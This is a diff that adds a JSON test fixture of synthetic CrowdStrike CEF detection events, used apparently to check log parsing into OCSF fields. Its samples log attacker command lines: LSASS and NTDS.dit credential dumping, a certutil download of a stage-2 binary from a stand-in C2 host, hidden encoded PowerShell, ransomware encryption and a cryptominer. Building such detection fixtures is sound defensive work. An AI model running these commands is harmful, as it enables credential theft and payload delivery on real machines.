@@ -1,0 +1,23 @@
+{
+  "id": "crowdstrike_siem_cef",
+  "category": "edr_xdr_ndr_endpoint",
+  "vendor": "Crowdstrike Siem CEF",
+  "description": "Enterprise edr xdr ndr endpoint telemetry (CEF) for Crowdstrike Siem CEF [wave2]",
+  "expected_format": "cef",
+  "expected_class_uids": [
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "finding_info.title"
+  ],
+  "samples": [
+    "<134>Nov 28 14:22:01 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|Suspicious PowerShell Encoded Execution|8|rt=1795875721000 externalId=ldt:0001:1001 dvchost=wkstn-alice.corp.example.com src=10.20.1.15 suser=CORP\\alice fname=powershell.exe filePath=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe fileHash=1111111111111111111111111111111111111111111111111111111111110001 cs1Label=CommandLine cs1=powershell.exe -NoP -W Hidden -Enc SQBFAFgA cs5Label=Tactic cs5=Execution cs6Label=Technique cs6=PowerShell act=process_blocked",
+    "<134>Nov 28 14:22:06 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|LSASS Memory Access via Comsvcs|10|rt=1795875726000 externalId=ldt:0002:1002 dvchost=wkstn-charlie.corp.example.com src=10.20.1.18 suser=CORP\\charlie fname=rundll32.exe filePath=C:\\Windows\\System32\\rundll32.exe fileHash=6666666666666666666666666666666666666666666666666666666666660006 cs1Label=CommandLine cs1=rundll32.exe comsvcs.dll, MiniDump 612 C:\\Temp\\lsass.dmp cs5Label=Tactic cs5=Credential Access cs6Label=Technique cs6=LSASS Memory act=process_killed",
+    "<134>Nov 28 14:22:11 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|Certutil Remote File Download|7|rt=1795875731000 externalId=ldt:0003:1003 dvchost=wkstn-bob.corp.example.com src=10.20.1.16 suser=CORP\\bob fname=certutil.exe filePath=C:\\Windows\\System32\\certutil.exe fileHash=4444444444444444444444444444444444444444444444444444444444440004 cs1Label=CommandLine cs1=certutil.exe -urlcache -f https://c2.example.net/stage2.bin C:\\Temp\\s2.bin cs5Label=Tactic cs5=Command and Control cs6Label=Technique cs6=Ingress Tool Transfer act=detected",
+    "<134>Nov 28 14:22:16 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|Ransomware Behavior Blocked|10|rt=1795875736000 externalId=ldt:0004:1004 dvchost=wkstn-dave.corp.example.com src=10.20.2.25 suser=CORP\\dave fname=enc.exe filePath=C:\\Users\\dave\\AppData\\Local\\Temp\\enc.exe fileHash=6666ffff6666ffff6666ffff6666ffff6666ffff6666ffff6666ffff66660006 cs1Label=CommandLine cs1=enc.exe --encrypt C:\\Users\\dave\\Documents cs5Label=Tactic cs5=Impact cs6Label=Technique cs6=Data Encrypted for Impact act=quarantined",
+    "<134>Nov 28 14:22:21 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|NTDS.dit Extraction Attempt|10|rt=1795875741000 externalId=ldt:0005:1005 dvchost=srv-dc-01.corp.example.com src=10.20.0.10 suser=CORP\\svc_ad_admin fname=ntdsutil.exe filePath=C:\\Windows\\System32\\ntdsutil.exe fileHash=3333333333333333333333333333333333333333333333333333333333330003 cs1Label=CommandLine cs1=ntdsutil ac i ntds ifm create full C:\\Temp\\ntds cs5Label=Tactic cs5=Credential Access cs6Label=Technique cs6=NTDS act=process_killed",
+    "<134>Nov 28 14:22:26 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|Linux Cryptominer Detected|8|rt=1795875746000 externalId=ldt:0006:1006 dvchost=srv-app-02.corp.example.com src=10.20.3.12 suser=root fname=xmrig filePath=/tmp/.cache/xmrig fileHash=3333cccc3333cccc3333cccc3333cccc3333cccc3333cccc3333cccc33330003 cs1Label=CommandLine cs1=./xmrig -o stratum+tcp://pool.example.net:3333 cs5Label=Tactic cs5=Impact cs6Label=Technique cs6=Resource Hijacking act=process_killed",
+    "<134>Nov 28 14:22:31 cs-siem-01 CEF:0|CrowdStrike|FalconHost|1.0|DetectionSummaryEvent|IIS Webshell Spawning Shell|9|rt=1795875751000 externalId=ldt:0007:1007 dvchost=srv-web-01.corp.example.com src=10.20.2.10 suser=IIS APPPOOL\\DefaultAppPool fname=cmd.exe filePath=C:\\Windows\\System32\\cmd.exe fileHash=2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb22220002 cs1Label=CommandLine cs1=cmd.exe /c whoami /priv cs5Label=Tactic cs5=Persistence cs6Label=Technique cs6=Web Shell act=process_blocked"
+  ]
+}
